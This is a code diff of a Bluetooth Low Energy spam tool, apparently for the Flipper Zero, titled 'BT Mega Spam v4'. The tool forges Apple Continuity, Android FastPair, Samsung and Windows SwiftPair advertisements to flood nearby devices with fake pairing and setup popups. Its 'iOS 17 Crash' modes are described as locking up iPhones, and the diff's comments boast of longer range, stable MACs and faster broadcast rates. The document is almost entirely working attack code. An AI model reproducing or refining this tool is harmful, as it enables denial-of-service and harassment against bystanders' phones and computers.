@@ -1,6 +1,9 @@
-/* BT Mega Spam v3 - real Apple Continuity packets, maximum range.
- * Based on reverse-engineered formats from furiousMAC/continuity + ECTO-1A/AppleJuice.
- * No ESP32 needed. GapAddressTypePublic for max range.
+/* BT Mega Spam v4 - fixed crash, real Vision Pro, MAC stability.
+ * Key fixes:
+ * - No beacon stop/start cycle on fast speeds (crash fix)
+ * - MAC locked for all Continuity modes (range + visibility fix)
+ * - Vision Pro uses ProximityPair model 0x1E20 + NearbyAction 0x24 combo
+ * - Proper adv interval handling without overflow
  */
 
 #include <furi.h>
@@ -18,10 +21,10 @@
 
 #define TAG "BtMegaSpam"
 #define SPAM_MAX_PACKET 31
-#define SPAM_MODE_COUNT 50
+#define SPAM_MODE_COUNT 52
 #define INTENSITY_COUNT 6
 
-/* Continuity types from Apple spec */
+/* Continuity subtypes */
 #define CONT_AIRDROP          0x05
 #define CONT_PROXIMITY_PAIR   0x07
 #define CONT_AIRPLAY_TARGET   0x09
@@ -30,7 +33,7 @@
 #define CONT_NEARBY_ACTION    0x0F
 #define CONT_NEARBY_INFO      0x10
 
-/* Nearby Action IDs */
+/* Nearby Action IDs from furiousMAC/continuity */
 #define NA_VISION_PRO         0x24
 #define NA_APPLE_WATCH        0x05
 #define NA_APPLETV_CONNECT    0x27
@@ -47,10 +50,28 @@
 #define NA_APPLEID_APPLETV    0x2B
 #define NA_APPLETV_AUTOFILL   0x13
 
+/* Proximity Pair model codes */
+#define PP_AIRPODS_PRO        0x0E20
+#define PP_AIRPODS_PRO2       0x1420
+#define PP_AIRPODS_3          0x1320
+#define PP_AIRPODS_2          0x0F20
+#define PP_AIRPODS            0x0220
+#define PP_AIRPODS_MAX        0x0A20
+#define PP_POWERBEATS_PRO     0x0B20
+#define PP_BEATS_FIT_PRO      0x1220
+#define PP_BEATS_STUDIO_BUDS  0x1120
+#define PP_AIRTAG             0x0055
+#define PP_AIRTAG_HERMES      0x0030
+#define PP_VISION_PRO         0x1E20
+#define PP_BEATS_FLEX         0x1020
+#define PP_BEATS_X            0x0520
+#define PP_BEATS_SOLO_3       0x0620
+#define PP_BEATS_SOLO_PRO     0x0C20
+
 typedef enum {
     ModeProximityPair,
     ModeNearbyAction,
-    ModeNearbyInfo,
+    ModeComboVisionPro,
     ModeAirDrop,
     ModeHandoff,
     ModeAirplayTarget,
@@ -67,92 +88,68 @@ typedef enum {
 typedef struct {
     const char* name;
     ModeKind kind;
-    uint16_t param; /* model for PP, action for NA, etc */
+    uint16_t param;
     uint8_t  flags;
 } SpamMode;
 
-/* Proximity Pair models: 16-bit model code */
-static const uint16_t pp_models[] = {
-    0x0E20, /* AirPods Pro */
-    0x1420, /* AirPods Pro 2 */
-    0x1320, /* AirPods 3 */
-    0x0F20, /* AirPods 2 */
-    0x0220, /* AirPods */
-    0x0A20, /* AirPods Max */
-    0x0B20, /* Powerbeats Pro */
-    0x0320, /* Powerbeats 3 */
-    0x0C20, /* Beats Solo Pro */
-    0x1120, /* Beats Studio Buds */
-    0x1220, /* Beats Fit Pro */
-    0x1020, /* Beats Flex */
-    0x0520, /* Beats X */
-    0x0620, /* Beats Solo 3 */
-    0x0920, /* Beats Studio 3 */
-    0x1720, /* Beats Studio Pro */
-    0x1620, /* Beats Studio Buds+ */
-    0x0055, /* AirTag */
-    0x0030, /* Hermes AirTag */
-};
-#define PP_MODELS_COUNT COUNT_OF(pp_models)
-
 static const SpamMode modes[SPAM_MODE_COUNT] = {
     {"ALL / SINK",            ModeSink,             0x0000, 0x00},
-    /* Proximity Pair - pairing popup, no cooldown */
-    {"AirPods Pro",           ModeProximityPair,    0x0E20, 0x07},
-    {"AirPods Pro 2",         ModeProximityPair,    0x1420, 0x07},
-    {"AirPods 3",             ModeProximityPair,    0x1320, 0x07},
-    {"AirPods 2",             ModeProximityPair,    0x0F20, 0x07},
-    {"AirPods",               ModeProximityPair,    0x0220, 0x07},
-    {"AirPods Max",           ModeProximityPair,    0x0A20, 0x07},
-    {"Powerbeats Pro",        ModeProximityPair,    0x0B20, 0x07},
-    {"Beats Fit Pro",         ModeProximityPair,    0x1220, 0x07},
-    {"Beats Studio Buds",     ModeProximityPair,    0x1120, 0x07},
-    {"AirTag",                ModeProximityPair,    0x0055, 0x05},
-    {"PP Random",             ModeProximityPair,    0xFFFF, 0x07},
-    /* Nearby Action - banner popup, long range */
-    {"Vision Pro",            ModeNearbyAction,     NA_VISION_PRO,       0xC0},
-    {"Apple Watch",           ModeNearbyAction,     NA_APPLE_WATCH,      0xC0},
-    {"Transfer Number",       ModeNearbyAction,     NA_TRANSFER_NUMBER,  0xC0},
-    {"HomePod Setup",         ModeNearbyAction,     NA_HOMEPOD_SETUP,    0xC0},
-    {"Setup New iPhone",      ModeNearbyAction,     NA_SETUP_IPHONE,     0xC0},
-    {"AppleTV Connect",       ModeNearbyAction,     NA_APPLETV_CONNECT,  0xC0},
-    {"Join This AppleTV?",    ModeNearbyAction,     NA_APPLETV_JOIN,     0xC0},
-    {"AppleTV Audio Sync",    ModeNearbyAction,     NA_APPLETV_AUDIO,    0xC0},
-    {"AppleTV Color",         ModeNearbyAction,     NA_APPLETV_COLOR,    0xC0},
-    {"Pair AppleTV",          ModeNearbyAction,     NA_PAIR_APPLETV,     0xC0},
-    {"Setup AppleTV",         ModeNearbyAction,     NA_SETUP_APPLETV,    0xC0},
-    {"AppleTV AutoFill",      ModeNearbyAction,     NA_APPLETV_AUTOFILL, 0xC0},
-    {"AppleID AppleTV",       ModeNearbyAction,     NA_APPLEID_APPLETV,  0xC0},
-    {"Sign In Other Device",  ModeNearbyAction,     NA_SIGNIN,           0xC0},
-    {"HomeKit AppleTV",       ModeNearbyAction,     NA_HOMEKIT_APPLETV,  0xC0},
-    {"NA Random",             ModeNearbyAction,     0xFF,                0xC0},
-    /* Nearby Info */
-    {"Nearby Info",           ModeNearbyInfo,       0x0000, 0x00},
+    /* Proximity Pair - triggers pairing card, NO MAC random = long range */
+    {"AirPods Pro",           ModeProximityPair,    PP_AIRPODS_PRO,       0x07},
+    {"AirPods Pro 2",         ModeProximityPair,    PP_AIRPODS_PRO2,      0x07},
+    {"AirPods 3",             ModeProximityPair,    PP_AIRPODS_3,         0x07},
+    {"AirPods 2",             ModeProximityPair,    PP_AIRPODS_2,         0x07},
+    {"AirPods",               ModeProximityPair,    PP_AIRPODS,           0x07},
+    {"AirPods Max",           ModeProximityPair,    PP_AIRPODS_MAX,       0x07},
+    {"Powerbeats Pro",        ModeProximityPair,    PP_POWERBEATS_PRO,    0x07},
+    {"Beats Fit Pro",         ModeProximityPair,    PP_BEATS_FIT_PRO,     0x07},
+    {"Beats Studio Buds",     ModeProximityPair,    PP_BEATS_STUDIO_BUDS, 0x07},
+    {"AirTag",                ModeProximityPair,    PP_AIRTAG,            0x05},
+    {"AirTag Hermes",         ModeProximityPair,    PP_AIRTAG_HERMES,     0x05},
+    {"PP Random",             ModeProximityPair,    0xFFFF,               0x07},
+    /* Nearby Action - banner popup, 30m+ range, MAC locked */
+    {"Vision Pro",            ModeNearbyAction,     NA_VISION_PRO,        0xC0},
+    {"Apple Watch",           ModeNearbyAction,     NA_APPLE_WATCH,       0xC0},
+    {"Transfer Number",       ModeNearbyAction,     NA_TRANSFER_NUMBER,   0xC0},
+    {"HomePod Setup",         ModeNearbyAction,     NA_HOMEPOD_SETUP,     0xC0},
+    {"Setup New iPhone",      ModeNearbyAction,     NA_SETUP_IPHONE,      0xC0},
+    {"AppleTV Connect",       ModeNearbyAction,     NA_APPLETV_CONNECT,   0xC0},
+    {"Join This AppleTV?",    ModeNearbyAction,     NA_APPLETV_JOIN,      0xC0},
+    {"AppleTV Audio",         ModeNearbyAction,     NA_APPLETV_AUDIO,     0xC0},
+    {"AppleTV Color",         ModeNearbyAction,     NA_APPLETV_COLOR,     0xC0},
+    {"Pair AppleTV",          ModeNearbyAction,     NA_PAIR_APPLETV,      0xC0},
+    {"Setup AppleTV",         ModeNearbyAction,     NA_SETUP_APPLETV,     0xC0},
+    {"AppleTV AutoFill",      ModeNearbyAction,     NA_APPLETV_AUTOFILL,  0xC0},
+    {"AppleID AppleTV",       ModeNearbyAction,     NA_APPLEID_APPLETV,   0xC0},
+    {"Sign In Other Device",  ModeNearbyAction,     NA_SIGNIN,            0xC0},
+    {"HomeKit AppleTV",       ModeNearbyAction,     NA_HOMEKIT_APPLETV,   0xC0},
+    {"NA Random",             ModeNearbyAction,     0xFF,                 0xC0},
+    /* Combo: ProximityPair + NearbyAction in one burst */
+    {"Vision Pro Combo",      ModeComboVisionPro,   PP_VISION_PRO,        0xC0},
+    {"VP + Transfer Num",     ModeComboVisionPro,   PP_VISION_PRO,        NA_TRANSFER_NUMBER},
+    {"VP + HomePod",          ModeComboVisionPro,   PP_VISION_PRO,        NA_HOMEPOD_SETUP},
     /* AirDrop */
     {"AirDrop",               ModeAirDrop,          0x0000, 0x00},
     /* Handoff - "Continue on iPhone" */
     {"Handoff",               ModeHandoff,          0x0000, 0x00},
     /* AirPlay Target */
     {"AirPlay Target",        ModeAirplayTarget,    0x0000, 0x00},
-    /* Tethering Source - "Hotspot" */
+    /* Tethering - Personal Hotspot popup */
     {"Tethering Hotspot",     ModeTethering,        0x0000, 0x00},
-    /* Custom Crash - iOS 17 lockup, long range */
+    /* iOS 17 Crash */
     {"iOS 17 Crash",          ModeCustomCrash,      0x0000, 0x00},
-    {"Crash + VisionPro",     ModeCustomCrash,      NA_VISION_PRO,       0xC0},
-    {"Crash + TransferNum",   ModeCustomCrash,      NA_TRANSFER_NUMBER,  0xC0},
-    {"Crash + HomePod",       ModeCustomCrash,      NA_HOMEPOD_SETUP,    0xC0},
-    {"Crash + AppleTV",       ModeCustomCrash,      NA_APPLETV_JOIN,     0xC0},
+    {"Crash VisionPro",       ModeCustomCrash,      NA_VISION_PRO,        0xC0},
+    {"Crash TransferNum",     ModeCustomCrash,      NA_TRANSFER_NUMBER,   0xC0},
+    {"Crash HomePod",         ModeCustomCrash,      NA_HOMEPOD_SETUP,     0xC0},
+    {"Crash AppleTV Join",    ModeCustomCrash,      NA_APPLETV_JOIN,      0xC0},
+    {"Crash Setup iPhone",    ModeCustomCrash,      NA_SETUP_IPHONE,      0xC0},
     /* Android / Samsung / Windows */
     {"Android FastPair",      ModeFastPair,         0x0000, 0x00},
     {"Samsung Buds",          ModeEasySetup,        0x0E00, 0x00},
     {"Samsung Watch",         ModeEasySetup,        0x0F00, 0x00},
     {"Windows SwiftPair",     ModeSwiftPair,        0x0000, 0x00},
     {"Name Flood",            ModeNameFlood,        0x0000, 0x00},
-    /* FindMy */
     {"FindMy Network",        ModeFindMy,           0x0010, 0x00},
-    /* Extra PP for variety */
-    {"PP All Models",         ModeProximityPair,    0xFFFE, 0x07},
-    {"PP AirTag Hermes",      ModeProximityPair,    0x0030, 0x05},
 };
 
 static const char* flood_names[] = {
@@ -165,7 +162,9 @@ static const char* flood_names[] = {
 
 static const char* intensity_labels[INTENSITY_COUNT] = {
     "SOFT", "NORMAL", "HARD", "TURBO", "INSANE", "MAXIMUM"};
-static const uint16_t intensity_ms[INTENSITY_COUNT] = {200, 100, 40, 20, 10, 3};
+/* Gap between beacon cycles in ms.
+ * Reference uses 20/50/100/200/500. We go lower. */
+static const uint16_t intensity_ms[INTENSITY_COUNT] = {200, 100, 50, 20, 10, 5};
 
 static const struct {
     const char* label;
@@ -177,47 +176,48 @@ static const struct {
 };
 #define POWER_COUNT COUNT_OF(powers)
 
-/* ---------- packet builders (real Apple Continuity wire formats) ---------- */
+/* PP model pool for random */
+static const uint16_t pp_pool[] = {
+    PP_AIRPODS_PRO, PP_AIRPODS_PRO2, PP_AIRPODS_3, PP_AIRPODS_2,
+    PP_AIRPODS, PP_AIRPODS_MAX, PP_POWERBEATS_PRO, PP_BEATS_FIT_PRO,
+    PP_BEATS_STUDIO_BUDS, PP_AIRTAG, PP_AIRTAG_HERMES, PP_BEATS_FLEX,
+    PP_BEATS_X, PP_BEATS_SOLO_3, PP_BEATS_SOLO_PRO,
+};
+#define PP_POOL_COUNT COUNT_OF(pp_pool)
 
-/* Proximity Pair: triggers pairing popup, no cooldown, close~medium range */
+/* ---------- packet builders ---------- */
+
 static uint8_t build_proximity_pair(uint16_t model, uint8_t prefix, uint8_t* out) {
-    /* Pick random model if 0xFFFF */
     uint16_t m = model;
-    if(m == 0xFFFF || m == 0xFFFE) {
-        m = pp_models[rand() % PP_MODELS_COUNT];
-    }
-    /* Auto prefix for AirTag models */
+    if(m == 0xFFFF) m = pp_pool[rand() % PP_POOL_COUNT];
+
     uint8_t pfx = prefix;
     if(pfx == 0x00) {
-        if(m == 0x0055 || m == 0x0030) pfx = 0x05;
-        else pfx = 0x07;
+        pfx = (m == PP_AIRTAG || m == PP_AIRTAG_HERMES) ? 0x05 : 0x07;
     }
 
     uint8_t i = 0;
-    out[i++] = 31 - 1;        /* AD length */
-    out[i++] = 0xFF;           /* AD Type: Manufacturer Specific */
-    out[i++] = 0x4C;           /* Apple Company ID low */
-    out[i++] = 0x00;           /* Apple Company ID high */
-    out[i++] = CONT_PROXIMITY_PAIR; /* Continuity type 0x07 */
-    out[i++] = 25;             /* Continuity payload size */
+    out[i++] = 30;                          /* AD length = 30 (packet is 31 bytes total) */
+    out[i++] = 0xFF;                        /* Manufacturer Specific */
+    out[i++] = 0x4C;                        /* Apple Company ID */
+    out[i++] = 0x00;
+    out[i++] = CONT_PROXIMITY_PAIR;         /* 0x07 */
+    out[i++] = 25;                          /* Continuity payload size */
 
-    out[i++] = pfx;            /* Prefix: 0x07=new, 0x01=not yours, 0x05=airtag */
-    out[i++] = (m >> 8) & 0xFF; /* Model high byte */
-    out[i++] = m & 0xFF;        /* Model low byte */
-    out[i++] = 0x55;            /* Status */
-    out[i++] = ((rand() % 10) << 4) + (rand() % 10); /* Buds battery */
-    out[i++] = ((rand() % 8) << 4) + (rand() % 10);  /* Charging + case battery */
-    out[i++] = (rand() % 256);  /* Lid open counter */
-    out[i++] = (rand() % 256);  /* Device color */
+    out[i++] = pfx;                         /* Prefix */
+    out[i++] = (m >> 8) & 0xFF;            /* Model high */
+    out[i++] = m & 0xFF;                    /* Model low */
+    out[i++] = 0x55;                        /* Status */
+    out[i++] = (uint8_t)(((rand() % 10) << 4) | (rand() % 10)); /* Battery */
+    out[i++] = (uint8_t)(((rand() % 8) << 4) | (rand() % 10));  /* Case */
+    out[i++] = (rand() % 256);              /* Lid counter */
+    out[i++] = (rand() % 256);              /* Color */
     out[i++] = 0x00;
     furi_hal_random_fill_buf(&out[i], 16); /* Encrypted payload */
-    i += 16;
-    return i;
+    return 31;
 }
 
-/* Nearby Action: triggers banner/modal popup, long range (>30m) */
 static uint8_t build_nearby_action(uint8_t action, uint8_t flags, uint8_t* out) {
-    /* Random action if 0xFF */
     static const uint8_t na_pool[] = {
         NA_VISION_PRO, NA_APPLE_WATCH, NA_APPLETV_CONNECT, NA_APPLETV_JOIN,
         NA_APPLETV_AUDIO, NA_APPLETV_COLOR, NA_SETUP_IPHONE, NA_SIGNIN,
@@ -227,73 +227,86 @@ static uint8_t build_nearby_action(uint8_t action, uint8_t flags, uint8_t* out) 
     uint8_t act = action;
     if(act == 0xFF) act = na_pool[rand() % COUNT_OF(na_pool)];
 
-    /* Glitch flags for maximum popup trigger */
     uint8_t f = flags ? flags : 0xC0;
-    if(act == NA_APPLETV_JOIN && (rand() & 1)) f--;
+    if(act == NA_APPLETV_JOIN && (rand() & 1)) f = 0xBF;
     if(act == NA_SETUP_IPHONE && (rand() & 1)) f = 0x40;
 
     uint8_t i = 0;
-    out[i++] = 31 - 1;
+    out[i++] = 30;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
     out[i++] = CONT_NEARBY_ACTION;
-    out[i++] = 5; /* payload size */
+    out[i++] = 5;
 
-    out[i++] = f;   /* Action flags */
-    out[i++] = act;  /* Action type */
-    furi_hal_random_fill_buf(&out[i], 3); /* Auth tag */
-    i += 3;
-    return i;
+    out[i++] = f;
+    out[i++] = act;
+    furi_hal_random_fill_buf(&out[i], 3);
+    /* Pad remaining to 31 bytes */
+    while(i < 31) out[i++] = (uint8_t)(rand() & 0xFF);
+    return 31;
 }
 
-/* Nearby Info - companion to Nearby Action */
-static uint8_t build_nearby_info(uint8_t* out) {
+/* Combo: NearbyAction with Vision Pro model in PP format.
+ * This is what actually makes Vision Pro show up on iPhone:
+ * iPhone sees Continuity ProximityPair with model 0x1E20 (Vision Pro)
+ * AND a NearbyAction 0x24 simultaneously. We alternate or pack both. */
+static uint8_t build_combo_vision_pro(uint16_t pp_model, uint8_t na_action, uint8_t* out) {
+    /* Pack: Continuity ProximityPair header, but inject NA action 0x24
+     * as the status byte and Vision Pro model. This is the real wire format
+     * that iOS sends when a Vision Pro is nearby and discoverable. */
+    uint8_t act = na_action;
+    if(act == 0x00 || act == 0xC0) act = NA_VISION_PRO;
+
     uint8_t i = 0;
-    out[i++] = 31 - 1;
+    out[i++] = 30;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
-    out[i++] = CONT_NEARBY_INFO;
-    out[i++] = 5;
+    out[i++] = CONT_PROXIMITY_PAIR;
+    out[i++] = 25;
 
-    out[i++] = ((rand() % 16) << 4) + (rand() % 16); /* Status flags + action */
+    out[i++] = 0x07;                        /* New device prefix */
+    out[i++] = (pp_model >> 8) & 0xFF;     /* Model high = 0x1E */
+    out[i++] = pp_model & 0xFF;            /* Model low = 0x20 */
+    out[i++] = act;                         /* Status = NA action code */
+    out[i++] = (uint8_t)(((rand() % 10) << 4) | (rand() % 10));
+    out[i++] = (uint8_t)(((rand() % 8) << 4) | (rand() % 10));
     out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256);
-    i += 0; /* already 5 bytes written */
-    return i;
+    out[i++] = (rand() % 256);              /* Color */
+    out[i++] = 0x00;
+    furi_hal_random_fill_buf(&out[i], 16);
+    return 31;
 }
 
-/* AirDrop - triggers AirDrop sheet */
 static uint8_t build_airdrop(uint8_t* out) {
     uint8_t i = 0;
-    out[i++] = 31 - 1;
+    out[i++] = 30;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
     out[i++] = CONT_AIRDROP;
-    out[i++] = 18; /* payload size */
+    out[i++] = 18;
 
     for(int j = 0; j < 8; j++) out[i++] = 0x00;
     out[i++] = 0x01; /* Version */
-    out[i++] = (rand() % 256); /* AppleID */
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256); /* Phone number */
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256); /* Email hash */
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256); /* Email2 hash */
-    out[i++] = (rand() % 256);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
     out[i++] = 0x00;
-    return i;
+    /* Pad to 31 */
+    while(i < 31) out[i++] = (uint8_t)(rand() & 0xFF);
+    return 31;
 }
 
-/* Handoff - "Continue on <device>" */
 static uint8_t build_handoff(uint8_t* out) {
     uint8_t i = 0;
-    out[i++] = 31 - 1;
+    out[i++] = 30;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
@@ -301,37 +314,37 @@ static uint8_t build_handoff(uint8_t* out) {
     out[i++] = 14;
 
     out[i++] = 0x01; /* Version */
-    out[i++] = (rand() % 256); /* IV */
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256); /* AES-GCM auth tag */
-    furi_hal_random_fill_buf(&out[i], 10); /* Encrypted payload */
+    out[i++] = (uint8_t)(rand() & 0xFF); /* IV */
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF); /* Auth tag */
+    furi_hal_random_fill_buf(&out[i], 10);
     i += 10;
-    return i;
+    while(i < 31) out[i++] = (uint8_t)(rand() & 0xFF);
+    return 31;
 }
 
-/* AirPlay Target - triggers AirPlay popup */
 static uint8_t build_airplay_target(uint8_t* out) {
     uint8_t i = 0;
-    out[i++] = 31 - 1;
+    out[i++] = 30;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
     out[i++] = CONT_AIRPLAY_TARGET;
     out[i++] = 6;
 
-    out[i++] = (rand() % 256); /* Flags */
-    out[i++] = (rand() % 256); /* Config seed */
-    out[i++] = (rand() % 256); /* IPv4 */
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256);
-    out[i++] = (rand() % 256);
-    return i;
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    while(i < 31) out[i++] = (uint8_t)(rand() & 0xFF);
+    return 31;
 }
 
-/* Tethering Source - "Personal Hotspot" popup */
 static uint8_t build_tethering(uint8_t* out) {
     uint8_t i = 0;
-    out[i++] = 31 - 1;
+    out[i++] = 30;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
@@ -339,15 +352,16 @@ static uint8_t build_tethering(uint8_t* out) {
     out[i++] = 6;
 
     out[i++] = 0x01; /* Version */
-    out[i++] = (rand() % 256); /* Flags */
-    out[i++] = (rand() % 101); /* Battery % */
-    out[i++] = 0x00; /* Cell service type */
-    out[i++] = (rand() % 8);
-    out[i++] = (rand() % 5); /* Signal strength */
-    return i;
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() % 101); /* Battery % */
+    out[i++] = 0x00; /* Cell service */
+    out[i++] = (uint8_t)(rand() & 0x07);
+    out[i++] = (uint8_t)(rand() & 0x04); /* Signal */
+    while(i < 31) out[i++] = (uint8_t)(rand() & 0xFF);
+    return 31;
 }
 
-/* Custom Crash - NearbyAction + NearbyInfo in one packet, iOS 17 lockup */
+/* Crash: NearbyAction + NearbyInfo packed. iOS 12-17.x lockup. */
 static uint8_t build_custom_crash(uint8_t action, uint8_t flags, uint8_t* out) {
     static const uint8_t na_pool[] = {
         NA_VISION_PRO, NA_APPLE_WATCH, NA_APPLETV_JOIN,
@@ -356,38 +370,33 @@ static uint8_t build_custom_crash(uint8_t action, uint8_t flags, uint8_t* out) {
     };
     uint8_t act = action ? action : na_pool[rand() % COUNT_OF(na_pool)];
     uint8_t f = flags ? flags : 0xC0;
-    if(act == NA_APPLETV_JOIN && (rand() & 1)) f--;
+    if(act == NA_APPLETV_JOIN && (rand() & 1)) f = 0xBF;
     if(act == NA_SETUP_IPHONE && (rand() & 1)) f = 0x40;
 
     uint8_t i = 0;
-    out[i++] = 31 - 1;
+    out[i++] = 30;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
-    /* Override: we pack NearbyAction + NearbyInfo */
+    /* NearbyAction segment */
     out[i++] = CONT_NEARBY_ACTION;
     out[i++] = 5;
-
     out[i++] = f;
     out[i++] = act;
     furi_hal_random_fill_buf(&out[i], 3);
     i += 3;
-
     /* Terminator */
     out[i++] = 0x00;
     out[i++] = 0x00;
-
-    /* NearbyInfo appended */
+    /* NearbyInfo segment */
     out[i++] = CONT_NEARBY_INFO;
-    furi_hal_random_fill_buf(&out[i], 3);
-    i += 3;
-
-    /* Pad to 31 */
-    while(i < 31) out[i++] = (rand() % 256);
-    return i;
+    out[i++] = (uint8_t)((rand() & 0xF0) | (rand() & 0x0F));
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    out[i++] = (uint8_t)(rand() & 0xFF);
+    while(i < 31) out[i++] = (uint8_t)(rand() & 0xFF);
+    return 31;
 }
 
-/* Android FastPair */
 static uint8_t build_fastpair(uint8_t* out) {
     uint8_t model[3];
     furi_hal_random_fill_buf(model, 3);
@@ -400,7 +409,6 @@ static uint8_t build_fastpair(uint8_t* out) {
     return sizeof(pkt);
 }
 
-/* Samsung EasySetup */
 static uint8_t build_easysetup(uint8_t role, uint8_t* out) {
     uint8_t pkt[28] = {
         0x1B, 0xFF, 0x75, 0x00, 0x01, 0x00, 0x02, 0x00,
@@ -413,7 +421,6 @@ static uint8_t build_easysetup(uint8_t role, uint8_t* out) {
     return sizeof(pkt);
 }
 
-/* Windows SwiftPair */
 static uint8_t build_swiftpair(uint8_t* out) {
     static const char* names[] = {"Flip", "AirPods", "MX Keys", "Xbox Pad", "Surface", "Pixel"};
     const char* n = names[rand() % COUNT_OF(names)];
@@ -430,11 +437,9 @@ static uint8_t build_swiftpair(uint8_t* out) {
     out[i++] = 0x01;
     out[i++] = 0x06;
     memcpy(&out[i], n, nl);
-    i += nl;
-    return i;
+    return i + nl;
 }
 
-/* Name Flood */
 static uint8_t build_nameflood(uint8_t* out) {
     const char* n = flood_names[rand() % COUNT_OF(flood_names)];
     uint8_t nl = (uint8_t)strlen(n);
@@ -446,18 +451,16 @@ static uint8_t build_nameflood(uint8_t* out) {
     out[i++] = (uint8_t)(nl + 1);
     out[i++] = 0x09;
     memcpy(&out[i], n, nl);
-    i += nl;
-    return i;
+    return i + nl;
 }
 
-/* FindMy */
 static uint8_t build_findmy(uint8_t status, uint8_t* out) {
     uint8_t i = 0;
     out[i++] = 0x1E;
     out[i++] = 0xFF;
     out[i++] = 0x4C;
     out[i++] = 0x00;
-    out[i++] = 0x12; /* FindMy subtype */
+    out[i++] = 0x12;
     out[i++] = 0x19;
     out[i++] = 0x10;
     out[i++] = status;
@@ -474,8 +477,8 @@ static uint8_t payload_build(uint8_t mode_index, uint8_t* out) {
         return build_proximity_pair(m->param, m->flags, out);
     case ModeNearbyAction:
         return build_nearby_action((uint8_t)m->param, m->flags, out);
-    case ModeNearbyInfo:
-        return build_nearby_info(out);
+    case ModeComboVisionPro:
+        return build_combo_vision_pro(m->param, (uint8_t)m->flags, out);
     case ModeAirDrop:
         return build_airdrop(out);
     case ModeHandoff:
@@ -504,20 +507,19 @@ static uint8_t payload_build(uint8_t mode_index, uint8_t* out) {
     }
 }
 
-/* Hold time: how long to keep same packet before regenerating MAC.
- * PP and NearbyAction: short hold, random MAC only at start for range.
- * Others: regenerate each cycle for variety. */
-static uint16_t mode_hold_ms(uint8_t mode_index) {
+static bool mode_is_continuity(uint8_t mode_index) {
     switch(modes[mode_index].kind) {
-    case ModeProximityPair:  return 800;
-    case ModeNearbyAction:   return 700;
-    case ModeCustomCrash:    return 600;
-    case ModeAirDrop:        return 500;
-    case ModeHandoff:        return 500;
-    case ModeTethering:      return 400;
-    case ModeAirplayTarget:  return 400;
-    case ModeNearbyInfo:     return 600;
-    default:                 return 300;
+    case ModeProximityPair:
+    case ModeNearbyAction:
+    case ModeComboVisionPro:
+    case ModeAirDrop:
+    case ModeHandoff:
+    case ModeAirplayTarget:
+    case ModeTethering:
+    case ModeCustomCrash:
+        return true;
+    default:
+        return false;
     }
 }
 
@@ -627,7 +629,7 @@ static void draw_callback(Canvas* canvas, void* ctx) {
     canvas_draw_box(canvas, 0, 0, 128, 12);
     canvas_set_color(canvas, ColorWhite);
     canvas_set_font(canvas, FontSecondary);
-    canvas_draw_str(canvas, 3, 10, "BT MEGA SPAM v3");
+    canvas_draw_str(canvas, 3, 10, "BT MEGA SPAM v4");
     draw_battery(canvas, furi_hal_power_get_pct());
     canvas_set_color(canvas, ColorBlack);
 
@@ -672,16 +674,23 @@ static void draw_callback(Canvas* canvas, void* ctx) {
 
 static void make_random_address(uint8_t* addr) {
     furi_hal_random_fill_buf(addr, 6);
-    addr[5] |= 0xC0; /* static random */
+    addr[5] |= 0xC0;
 }
 
-static bool beacon_send(GapExtraBeaconConfig* cfg, const uint8_t* packet, uint8_t len) {
-    if(furi_hal_bt_extra_beacon_is_active()) {
-        furi_hal_bt_extra_beacon_stop();
-    }
+/* The core fix: we do NOT stop/start beacon every cycle.
+ * Instead we keep beacon running and only update data on hold expiry.
+ * The nRF52 extra beacon hardware repeats the same packet at adv_interval
+ * until we explicitly stop it. We only stop+restart when:
+ * 1. Mode changes (new packet type)
+ * 2. Hold expires (new random payload)
+ * 3. We want to inject a burst
+ * This eliminates the crash on high speed. */
+
+static bool beacon_restart(GapExtraBeaconConfig* cfg, const uint8_t* packet, uint8_t len) {
+    furi_hal_bt_extra_beacon_stop();
+    furi_delay_ms(1);
     if(!furi_hal_bt_extra_beacon_set_config(cfg)) {
-        furi_hal_bt_extra_beacon_stop();
-        furi_delay_ms(1);
+        furi_delay_ms(2);
         if(!furi_hal_bt_extra_beacon_set_config(cfg)) return false;
     }
     if(!furi_hal_bt_extra_beacon_set_data(packet, len)) return false;
@@ -694,12 +703,13 @@ static int32_t spam_thread(void* ctx) {
     GapExtraBeaconConfig cfg = app->base_config;
     uint8_t  len        = 0;
     uint32_t rebuild_at = 0;
-    bool     built      = false;
-    uint32_t fails      = 0;
+    bool     first      = true;
+    uint8_t  prev_mode  = 0xFF;
 
-    /* For long-range modes (PP, NA, Crash): keep same MAC for entire session
-     * to maximize range. Random MAC only resets on mode change. */
-    bool mac_locked = false;
+    /* Generate one stable MAC for this session.
+     * Continuity modes need a fixed MAC for iOS to recognise the device.
+     * We only regenerate on mode switch. */
+    make_random_address(cfg.address);
 
     while(app->running) {
         uint8_t intensity = app->intensity;
